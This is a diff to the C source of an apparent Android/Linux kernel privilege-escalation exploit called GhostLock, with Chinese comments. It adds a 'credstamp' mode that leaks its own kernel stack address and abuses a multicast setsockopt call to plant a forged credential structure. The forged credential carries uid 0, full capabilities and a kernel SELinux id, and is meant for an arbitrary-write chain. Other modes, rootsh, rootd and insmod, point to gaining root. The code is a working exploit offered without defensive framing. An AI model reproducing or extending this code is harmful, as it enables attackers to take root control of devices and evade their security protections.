@@ -2413,6 +2413,74 @@ static int run_stage(uint64_t pc, uint64_t right);
 /* One full GhostLock stage: create the dangling waiter and trigger the
  * rb_erase_cached write  *(right) = pc  (plus the collateral *(pc+8) = right).
  * Returns 0 on success.  W is left spinning so its stack stays mapped. */
+/* A245: fake cred 载体进程 —— 自泄漏栈基 → MCAST 把 cred 写进自己的内核栈 → 纯用户态自旋
+ * cred 布局（4.19）：usage@0 uid@4 gid@8 suid@0xc sgid@0x10 euid@0x14 egid@0x18
+ *                    fsuid@0x1c fsgid@0x20 securebits@0x24
+ *                    cap_inh@0x28 cap_permitted@0x30 cap_effective@0x38 cap_bset@0x40 cap_ambient@0x48
+ *                    user@0x60 user_ns@0x68 group_info@0x70 security@0x78
+ * 载体落点 = g_stack_base + 0x3c60 + 0x40（与 stamp_waiter 同一个 syscall 深度） */
+static int do_credstamp(void)
+{
+    unsigned char buf[0x200];
+    struct sockaddr_in sad;
+    unsigned int itf = 0; unsigned short af = 2;
+    uint64_t user_ns = getenv("G12_CRED_USER_NS") ? strtoull(getenv("G12_CRED_USER_NS"), NULL, 0) : 0;
+    uint64_t security = getenv("G12_CRED_SECURITY") ? strtoull(getenv("G12_CRED_SECURITY"), NULL, 0) : 0;
+    uint64_t user = getenv("G12_CRED_USER") ? strtoull(getenv("G12_CRED_USER"), NULL, 0) : 0;
+    uint64_t grp = getenv("G12_CRED_GROUP_INFO") ? strtoull(getenv("G12_CRED_GROUP_INFO"), NULL, 0) : 0;
+    int s, r;
+    leak_own_stack();
+    if (!g_stack_base) { printf("[credstamp] stack leak failed\n"); return 1; }
+    memset(buf, 0, sizeof buf);
+    /* 组/源地址等必填字段（拷贝先于校验，返回什么错误都不影响涂层） */
+    memcpy(buf + 0, &itf, 4);
+    memcpy(buf + 8, &af, 2);
+    *(uint32_t *)(buf + 0x0c) = htonl(0xEFFF0001UL);
+    memcpy(buf + 0x88, &af, 2);
+    *(uint32_t *)(buf + 0x8c) = htonl(0x7f000001UL);
+    /* ---- fake cred 放在 buf+0x40 ---- */
+    {
+        unsigned char *c = buf + 0x40;
+        *(uint32_t *)(c + 0x00) = 0x400;         /* usage */
+        *(uint32_t *)(c + 0x04) = 0;             /* uid  */
+        *(uint32_t *)(c + 0x08) = 0;             /* gid  */
+        *(uint32_t *)(c + 0x0c) = 0;             /* suid */
+        *(uint32_t *)(c + 0x10) = 0;             /* sgid */
+        *(uint32_t *)(c + 0x14) = 0;             /* euid */
+        *(uint32_t *)(c + 0x18) = 0;             /* egid */
+        *(uint32_t *)(c + 0x1c) = 0;             /* fsuid*/
+        *(uint32_t *)(c + 0x20) = 0;             /* fsgid*/
+        *(uint32_t *)(c + 0x24) = 0;             /* securebits */
+        *(uint64_t *)(c + 0x30) = 0x3ffffffffffULL;   /* cap_permitted */
+        *(uint64_t *)(c + 0x38) = 0x3ffffffffffULL;   /* cap_effective */
+        *(uint64_t *)(c + 0x40) = 0x3ffffffffffULL;   /* cap_bset      */
+        *(uint64_t *)(c + 0x60) = user;
+        *(uint64_t *)(c + 0x68) = user_ns;
+        *(uint64_t *)(c + 0x70) = grp;
+        *(uint64_t *)(c + 0x78) = security;
+    }
+    /* 假 security blob：sid=1(SECINITSID_KERNEL) 放 buf+0xd0 */
+    *(uint32_t *)(buf + 0xd0) = 1;               /* osid */
+    *(uint32_t *)(buf + 0xd4) = 1;               /* sid  */
+    s = socket(AF_INET, SOCK_DGRAM, 0);
+    errno = 0;
+    r = setsockopt(s, IPPROTO_IP, 46 /* MCAST_JOIN_SOURCE_GROUP */, buf, 264);
+    printf("[credstamp] base=%#llx cred_addr=%#llx blob=%#llx ret=%d errno=%d\n",
+           (unsigned long long)g_stack_base,
+           (unsigned long long)(g_stack_base + 0x3c60 + 0x40),
+           (unsigned long long)(g_stack_base + 0x3c60 + 0xd0), r, errno);
+    fflush(stdout);
+    {   /* 把地址落盘，供 main 进程读取 */
+        int f = open("/data/local/tmp/gl_cred_addr", O_WRONLY|O_CREAT|O_TRUNC, 0644);
+        if (f >= 0) { char b[64]; int n = snprintf(b, sizeof b, "%llx %llx\n",
+                          (unsigned long long)(g_stack_base + 0x3c60 + 0x40),
+                          (unsigned long long)(g_stack_base + 0x3c60 + 0xd0));
+                      if (write(f, b, n) > 0) fsync(f); close(f); }
+    }
+    for (;;) __asm__ __volatile__("yield" ::: "memory");   /* 纯用户态自旋 */
+    return 0;
+}
+
 static int run_stage(uint64_t pc, uint64_t right)
 {
     /* Each stage gets its own futex words: a stage leaves its H_B blocked on
@@ -2740,6 +2808,7 @@ int main(int argc, char **argv)
     else if (argc > 1 && !strcmp(argv[1], "rootsh")) g_probe = 29;
     else if (argc > 1 && !strcmp(argv[1], "rootd")) g_probe = 30;
     else if (argc > 1 && !strcmp(argv[1], "rootd3")) g_probe = 31;
+    else if (argc > 1 && !strcmp(argv[1], "credstamp")) g_probe = 40;   /* A245: fake cred 载体进程 */
     else if (argc > 1 && !strcmp(argv[1], "insmod")) g_probe = 51;
     else if (argc > 1 && !strcmp(argv[1], "sukisu")) g_probe = 52;
     /* mode 51: "insmod [ko]"  - load a module in this process, then exit
@@ -2823,6 +2892,7 @@ int main(int argc, char **argv)
         if (!g_my_cred) { printf("[!] cred leak failed\n"); return 1; }
     }
 
+    if (g_probe == 40) return do_credstamp();          /* A245: fake cred 载体进程 */
     if (g_probe == 28 || g_probe == 29 || g_probe == 30 || g_probe == 31 ||
         g_probe == 51 || g_probe == 52) {
         /* Three writes in one process, each in its own stage:
